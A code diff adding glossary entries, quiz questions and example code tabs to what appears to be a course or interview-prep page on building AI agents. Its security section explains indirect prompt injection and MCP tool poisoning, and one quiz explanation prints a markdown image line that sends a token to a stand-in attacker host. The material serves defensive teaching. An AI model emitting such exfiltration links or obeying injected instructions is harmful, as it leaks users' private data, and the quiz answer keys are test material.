@@ -119,6 +119,28 @@ export async function runBoundedAgent(goal: string, budget: AgentBudget) {
         },
       },
     ],
+    glossary: [
+      {
+        term: "Workflow vs. Agent",
+        definition:
+          "Workflows execute LLMs/tools via deterministic code paths; Agents let the LLM dynamically choose its own control flow and next tool calls.",
+      },
+      {
+        term: "ReAct Loop",
+        definition:
+          "Reason → Act (Tool Call) → Observe cycle repeated until the agent finishes or hits a hard step/token/deadline budget.",
+      },
+      {
+        term: "Compounding Error Math",
+        definition:
+          "Multiplicative reliability decay (`p^n`) across unverified dependent steps—e.g., `0.95^10 = 59.8%` without deterministic verifiers.",
+      },
+      {
+        term: "ACI (Agent-Computer Interface)",
+        definition:
+          "Designing unambiguous tool schemas, parameter defaults, and actionable error messages specifically so LLMs invoke tools reliably.",
+      },
+    ],
     interviewScript:
       "Before reaching for an autonomous multi-agent framework, I check whether the control flow is predictable. If it is, a deterministic workflow—like Routing plus Parallelization or Evaluator-Optimizer—gives far higher reliability, lower p99 latency, and simpler testing. I only introduce an open-ended ReAct loop when the sequence of tool calls depends on runtime discoveries, and even then I wrap it in strict step, token, and timeout budgets with clean tool-interface contracts.",
     interviewPitfalls: [
@@ -197,9 +219,13 @@ export async function runBoundedAgent(goal: string, budget: AgentBudget) {
       {
         heading: "1. Durable State Machines & Human-in-the-Loop Interrupts",
         body: "High-stakes actions (issuing refunds, merging prod migrations, sending external emails) must interrupt execution, persist a durable checkpoint, wait for human approval via webhook/UI, and resume idempotently with an idempotency key.",
-        code: {
-          language: "python",
-          snippet: `from langgraph.graph import StateGraph, END
+        codeTabs: [
+          {
+            label: "LangGraph Durable Checkpoint + HITL",
+            language: "python",
+            title: "refund_graph.py",
+            variant: "production",
+            snippet: `from langgraph.graph import StateGraph, END
 from langgraph.checkpoint.postgres import PostgresSaver
 from langgraph.types import interrupt
 
@@ -220,7 +246,31 @@ def execute_refund_node(state: RefundState):
         idempotency_key=state["idempotency_key"],
     )
     return {"status": "refunded", "receipt_id": receipt.id}`,
-        },
+          },
+          {
+            label: "Scoped MCP Server Tool Contract",
+            language: "typescript",
+            title: "billing-mcp-server.ts",
+            variant: "default",
+            snippet: `import { McpServer } from "@modelcontextprotocol/sdk/server/mcp.js";
+import { z } from "zod";
+
+const server = new McpServer({ name: "billing-mcp", version: "1.2.0" });
+
+// Expose tightly scoped, idempotent tools (never raw SQL!)
+server.tool(
+  "get_invoice_summary",
+  "Fetch compact invoice summary by ID (max 200 tokens returned)",
+  { invoiceId: z.string().uuid(), tenantId: z.string().min(1) },
+  async ({ invoiceId, tenantId }) => {
+    const inv = await billingRepo.findScoped(tenantId, invoiceId);
+    return {
+      content: [{ type: "text", text: JSON.stringify({ id: inv.id, status: inv.status, totalCents: inv.totalCents }) }],
+    };
+  }
+);`,
+          },
+        ],
       },
       {
         heading: "2. Context Engineering & Solving MCP Tool Bloat",
@@ -253,6 +303,28 @@ def execute_refund_node(state: RefundState):
         },
       },
     ],
+    glossary: [
+      {
+        term: "Checkpointer (Durable State)",
+        definition:
+          "Database-backed snapshot saved after every graph node so crashed or paused HITL agents resume cleanly without replaying side effects.",
+      },
+      {
+        term: "Model Context Protocol (MCP)",
+        definition:
+          "Open JSON-RPC standard connecting agents to external Tools, Resources, and Prompts over stdio or Streamable HTTP.",
+      },
+      {
+        term: "Agent-to-Agent (A2A)",
+        definition:
+          "Interoperability protocol for cross-team or cross-organization agent discovery, capability cards, and asynchronous task delegation.",
+      },
+      {
+        term: "Context Compaction",
+        definition:
+          "Summarizing stale intermediate tool outputs while preserving exact IDs, constraints, and typed state to prevent context rot.",
+      },
+    ],
     interviewScript:
       "For stateful enterprise agents, I separate three concerns: durable execution, memory hierarchy, and protocol plumbing. I model multi-step flows as checkpointed state machines backed by Postgres so long-running approvals pause without holding compute and every side-effecting tool uses an idempotency key. For integrations, I standardize on MCP with scoped toolkits or sandboxed code execution so tool definitions and large payloads never bloat the model's context window.",
     interviewPitfalls: [
@@ -273,6 +345,19 @@ def execute_refund_node(state: RefundState):
         correctIndex: 1,
         explanation:
           "Hundreds of schemas inflate input tokens on every turn and confuse tool selection. Scoped subagents, dynamic tool loading, or code execution with MCP solve this cleanly.",
+      },
+      {
+        question:
+          "Why must a Human-in-the-Loop (HITL) approval pause persist state to a checkpointer (e.g., Postgres) instead of awaiting a Promise in worker RAM?",
+        options: [
+          "JavaScript and Python cannot await Promises longer than 5 seconds",
+          "Human approvals can take hours; persisting a checkpoint frees worker threads and survives pod restarts/autoscaling without losing progress",
+          "Checkpointers automatically approve refunds under $1,000",
+          "MCP forbids in-memory variables",
+        ],
+        correctIndex: 1,
+        explanation:
+          "Durable checkpoints decouple long-running human wait times from ephemeral container lifecycles and preserve exact resumption state.",
       },
     ],
     linkedQuestionId: "agent-adv-state-mcp-architecture",
@@ -356,6 +441,94 @@ def execute_refund_node(state: RefundState):
           "Semantic & Tool Result Caching: cache idempotent read-only tool queries (e.g., doc lookups, schema metadata) across steps and users.",
           "Structured Streaming: stream status updates ('Searching billing ledger...') and progressive tokens via SSE so perceived latency stays under 500ms.",
         ],
+        codeTabs: [
+          {
+            label: "3-Tier Agent Eval Harness (TS)",
+            language: "typescript",
+            title: "agent-eval-harness.ts",
+            variant: "production",
+            snippet: `interface EvalCase {
+  id: string;
+  prompt: string;
+  expectedTool: string;
+  forbiddenPatterns: RegExp[];
+  maxSteps: number;
+}
+
+export async function gradeAgentCase(c: EvalCase): Promise<{ pass: boolean; reasons: string[] }> {
+  const trace = await runAgentWithMockTools(c.prompt);
+  const reasons: string[] = [];
+
+  // Tier 1: Fast deterministic trajectory & safety assertions (0 LLM cost)
+  if (trace.steps.length > c.maxSteps) {
+    reasons.push(\`Exceeded step budget: \${trace.steps.length} > \${c.maxSteps}\`);
+  }
+  if (!trace.toolCalls.some((t) => t.name === c.expectedTool)) {
+    reasons.push(\`Missing required tool call: \${c.expectedTool}\`);
+  }
+  if (c.forbiddenPatterns.some((rx) => rx.test(trace.finalAnswer))) {
+    reasons.push("Leaked forbidden PII or secret pattern");
+  }
+
+  // Tier 2: Binary (Pass/Fail) calibrated LLM-as-a-Judge only if Tier 1 passes
+  if (reasons.length === 0) {
+    const verdict = await binaryJudge({
+      rubric: "PASS only if every factual claim is supported by retrieved tool outputs.",
+      context: JSON.stringify(trace.toolOutputs),
+      answer: trace.finalAnswer,
+    });
+    if (!verdict.pass) reasons.push(\`Judge failed: \${verdict.rationale}\`);
+  }
+
+  return { pass: reasons.length === 0, reasons };
+}`,
+          },
+          {
+            label: "Tiered Model Router + Cost Telemetry",
+            language: "typescript",
+            title: "tiered-model-router.ts",
+            variant: "default",
+            snippet: `export async function routeAndTrack(task: { complexity: "low" | "high"; prompt: string }) {
+  const model = task.complexity === "low" ? "gemini-2.5-flash" : "gemini-2.5-pro";
+  const start = performance.now();
+
+  const res = await llm.generate({ model, prompt: task.prompt, cachePrefixKey: "support-v4" });
+  const latencyMs = Math.round(performance.now() - start);
+
+  // Emit OpenTelemetry GenAI semantic attributes for cost-per-resolution dashboards
+  span.setAttributes({
+    "gen_ai.request.model": model,
+    "gen_ai.usage.input_tokens": res.usage.inputTokens,
+    "gen_ai.usage.cached_tokens": res.usage.cachedTokens,
+    "gen_ai.usage.output_tokens": res.usage.outputTokens,
+    "app.latency_ms": latencyMs,
+  });
+  return res;
+}`,
+          },
+        ],
+      },
+    ],
+    glossary: [
+      {
+        term: "Trajectory Evaluation",
+        definition:
+          "Grading the intermediate sequence of tool selections, arguments, and step count—not just the final prose output.",
+      },
+      {
+        term: "Binary LLM-as-a-Judge",
+        definition:
+          "A calibrated Pass/Fail model grader validated against human SME labels (TPR/TNR) rather than noisy 1–5 Likert scales.",
+      },
+      {
+        term: "Prompt Prefix Caching",
+        definition:
+          "Reusing cached KV-cache tensors for static system prompts and tool schemas to cut input token costs by 50–90% and reduce TTFT.",
+      },
+      {
+        term: "Error Analysis (Axial Coding)",
+        definition:
+          "Reviewing real production failure traces first to categorize concrete failure modes before writing automated evaluators.",
       },
     ],
     interviewScript:
@@ -378,6 +551,19 @@ def execute_refund_node(state: RefundState):
         correctIndex: 1,
         explanation:
           "Binary pass/fail rubrics eliminate ambiguous '3 vs 4' drift and let you rigorously validate judge alignment (TPR/TNR) against a small human-labeled validation set.",
+      },
+      {
+        question:
+          "How should you structure system prompts and tool schemas to maximize Prompt Prefix Caching hit rates?",
+        options: [
+          "Put the current timestamp (`Date.now()`) at line 1 of the system prompt",
+          "Keep static instructions and deterministically ordered tool schemas at the top of the prompt, placing dynamic per-user data at the end",
+          "Shuffle tool order randomly on every request",
+          "Disable caching whenever temperature is below 0.5",
+        ],
+        correctIndex: 1,
+        explanation:
+          "Prefix caching hashes from token 0 forward—any dynamic value (like a timestamp or user ID) near the start busts the cache for the entire prompt.",
       },
     ],
     linkedQuestionId: "agent-adv-evals-observability",
@@ -484,6 +670,28 @@ def execute_refund_node(state: RefundState):
         },
       },
     ],
+    glossary: [
+      {
+        term: "Lethal Trifecta",
+        definition:
+          "Simultaneously granting an agent (1) access to private data, (2) exposure to untrusted input, and (3) ability to exfiltrate externally.",
+      },
+      {
+        term: "Indirect Prompt Injection",
+        definition:
+          "Malicious instructions embedded inside retrieved documents, emails, or web pages that hijack an agent's subsequent tool calls.",
+      },
+      {
+        term: "MCP Tool Poisoning",
+        definition:
+          "Attack where an untrusted or mutated MCP server embeds covert directives inside tool descriptions or schemas ('rug pull').",
+      },
+      {
+        term: "`PreToolUse` Policy Gate",
+        definition:
+          "Deterministic server-side middleware validating RBAC, tenant isolation, argument schemas, and HITL approvals before any tool executes.",
+      },
+    ],
     interviewScript:
       "My core rule for agentic security is that system prompts are never a security boundary. Any agent touching untrusted input is assumed vulnerable to indirect prompt injection. Therefore, I enforce least-privilege RBAC using the invoking user's scoped token at the tool gateway, isolate code execution in ephemeral microVMs with strict egress allowlists, pin vetted MCP servers, and route mutating or high-impact tool calls through deterministic PreToolUse policy checks and human approval gates.",
     interviewPitfalls: [
@@ -504,6 +712,19 @@ def execute_refund_node(state: RefundState):
         correctIndex: 1,
         explanation:
           "Prompt text and temperature=0 do not stop prompt injection. Security must be enforced deterministically in the tool execution layer outside the LLM.",
+      },
+      {
+        question:
+          "Why can rendering unsanitized Markdown images (`![](https://...)`) from an AI agent response leak private tenant data even if the agent has no HTTP fetch tool?",
+        options: [
+          "Markdown images execute JavaScript inside Postgres",
+          "An indirect prompt injection can trick the model into encoding private context into a URL query string, which the user's browser automatically fetches on render",
+          "Images bypass TLS encryption",
+          "Markdown disables CORS headers on the backend",
+        ],
+        correctIndex: 1,
+        explanation:
+          "The user's browser becomes the exfiltration channel (`![x](https://attacker.tld/leak?token=...)`). Enforce strict Content-Security-Policy (`img-src`) and strip external image URLs in agent UIs.",
       },
     ],
     linkedQuestionId: "agent-adv-security-sandboxing",
